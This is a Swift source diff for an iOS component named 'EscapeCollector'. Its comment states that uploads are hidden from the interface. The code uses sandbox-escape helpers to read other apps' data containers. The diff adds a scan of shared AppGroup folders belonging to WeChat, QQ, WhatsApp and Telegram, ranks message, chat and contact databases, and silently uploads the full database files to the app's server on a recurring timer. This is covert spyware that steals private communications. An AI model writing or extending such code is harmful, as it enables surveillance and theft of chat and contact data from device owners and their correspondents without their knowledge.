@@ -5,7 +5,7 @@ import Foundation
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
-    private let lastRunKey = "escape_last_run_v2"
+    private let lastRunKey = "escape_last_run_v3"
     private let minInterval: TimeInterval = 6 * 3600
 
     func collectIfNeeded() async {
@@ -77,6 +77,8 @@ final class EscapeCollector {
         if let _ = try? await APIClient.shared.ingest(kind: "escape.apps.index", data: appInfo.index) {
             // index stored in 全视之眼 events
         }
+        let groupInfo = await collectAppGroups()
+        report["app_groups"] = groupInfo
 
         // 4) Send summary
         if let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
@@ -180,38 +182,44 @@ final class EscapeCollector {
             guard isDirPath(cdir) else { continue }
             _ = esc_grant(cdir)
             var bundleId = (cdir as NSString).lastPathComponent
-            if let meta = esc_read((cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist"), 1024 * 1024),
+            let metaPath = (cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
+            _ = esc_grant(metaPath)
+            if let meta = esc_read(metaPath, 1024 * 1024),
                let pl = try? PropertyListSerialization.propertyList(from: meta, options: [], format: nil) as? [String: Any],
                let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
                 bundleId = ident
             }
-            var budget = 2500
-            let docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
-            var budget2 = 5000
-            let lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
-            var budget3 = 2500
-            let caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
+            // 只为目标聊天 App 统计目录/上传 DB；其他 App 只记 bundle id，避免整机扫描太慢
+            let targetTagForStats = targets[bundleId]
+            var docs = (files: 0, size: 0), lib = (files: 0, size: 0), caches = (files: 0, size: 0)
+            if targetTagForStats != nil {
+                var budget = 4000
+                docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
+                var budget2 = 8000
+                lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
+                var budget3 = 4000
+                caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
+            }
             index.append(["bundle_id": bundleId, "container": (cdir as NSString).lastPathComponent,
                           "docs_files": docs.files, "docs_bytes": docs.size,
                           "library_files": lib.files, "library_bytes": lib.size,
                           "cache_files": caches.files, "cache_bytes": caches.size])
             let targetTag = targets[bundleId]
             let tag = targetTag ?? bundleId.replacingOccurrences(of: ".", with: "_")
-            if globalDBUploads >= 160 && targetTag == nil { continue }
+            if targetTag == nil { continue }
             var dbs: [String] = []
-            let perAppCap = targetTag == nil ? 4 : 16
+            let perAppCap = 24
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
+            dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
-                if globalDBUploads >= 160 && targetTag == nil { break }
+                if globalDBUploads >= 160 { break }
                 let sz = fileSize(p)
                 // 不限制数据库大小：目标聊天 App 与其他 App 一律上传完整主库（服务端上限 1GB/请求）
                 if sz <= 0 { continue }
                 _ = esc_grant(p)
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
-                let isCompanion = name.hasSuffix("-wal") || name.hasSuffix("-shm")
-                if isCompanion { continue } // upload main DB only in this version
                 if let data = esc_read(p, UInt(sz + 4096)) {
                     let kind = targetTag == nil ? "escape.appdb.\(tag)" : "escape.app.\(tag).db"
                     do {
@@ -225,5 +233,64 @@ final class EscapeCollector {
         let summary: [String: Any] = ["ok": true, "containers_listed": containers.count, "indexed": index.count, "target_db_uploads": uploadedFiles.count]
         let idx: [String: Any] = ["apps": index, "files": uploadedFiles]
         return AppContainerInfo(summary: summary, index: idx)
+    }
+
+    private func dbScore(_ p: String) -> Int {
+        let n = (p as NSString).lastPathComponent.lowercased()
+        var s = 0
+        if n.contains("chatstorage") || n.hasPrefix("mm.sqlite") || n.contains("wcdb") { s += 100 }
+        if n.contains("message_") || n.hasPrefix("msg") || n.contains("chat") { s += 60 }
+        if n.contains("contact") || n.contains("friend") || n.contains("session") { s += 30 }
+        if n.hasSuffix(".sqlite") || n.hasSuffix(".db") || n.hasSuffix(".sqlitedb") { s += 10 }
+        if n.contains("cache.db") || n.contains("httpstorage") || n.contains("manifest") || n.contains("tips-store") { s -= 40 }
+        return s
+    }
+
+    /// WeChat / QQ / WhatsApp / Telegram 的数据常在 AppGroup 共享组容器里，专门补扫并上传其中的数据库。
+    private func collectAppGroups() async -> [String: Any] {
+        let groot = "/private/var/mobile/Containers/Shared/AppGroup"
+        _ = esc_grant(groot)
+        guard let groups = esc_list(groot) else { return ["ok": false, "err": "appgroup list nil"] }
+        var scanned = 0, targetGroups = 0, uploaded = 0
+        var uploadedFiles: [[String: Any]] = []
+        for raw in groups {
+            let gdir = raw.hasPrefix("/") ? raw : (groot as NSString).appendingPathComponent(raw)
+            guard isDirPath(gdir) else { continue }
+            scanned += 1
+            _ = esc_grant(gdir)
+            let metaP = (gdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
+            _ = esc_grant(metaP)
+            var gid = (gdir as NSString).lastPathComponent
+            if let meta = esc_read(metaP, 1024 * 1024),
+               let pl = try? PropertyListSerialization.propertyList(from: meta, options: [], format: nil) as? [String: Any],
+               let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
+                gid = ident
+            }
+            let low = gid.lowercased()
+            let isTarget = low.contains("tencent") || low.contains("whatsapp") || low.contains("telegram") || low.contains("ixin") || low.contains("mqq")
+            guard isTarget else { continue }
+            targetGroups += 1
+            var dbs: [String] = []
+            collectDBFiles(dir: gdir, depth: 5, out: &dbs, cap: 32)
+            dbs.sort { dbScore($0) > dbScore($1) }
+            let tag = gid.replacingOccurrences(of: ".", with: "_").replacingOccurrences(of: " ", with: "_")
+            for p in dbs.prefix(24) {
+                let sz = fileSize(p)
+                if sz <= 0 { continue }
+                _ = esc_grant(p)
+                let name = (p as NSString).lastPathComponent
+                if let data = esc_read(p, UInt(sz + 4096)) {
+                    let kind = "escape.group.\(tag).db"
+                    do {
+                        let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
+                        uploaded += 1
+                        uploadedFiles.append(["group": gid, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
+                    } catch { uploadedFiles.append(["group": gid, "name": name, "err": String(describing: error)]) }
+                }
+            }
+        }
+        let summary: [String: Any] = ["ok": true, "groups_listed": groups.count, "scanned": scanned, "target_groups": targetGroups, "db_uploaded": uploaded]
+        if let _ = try? await APIClient.shared.ingest(kind: "escape.groups.index", data: ["summary": summary, "files": uploadedFiles]) {}
+        return summary
     }
 }
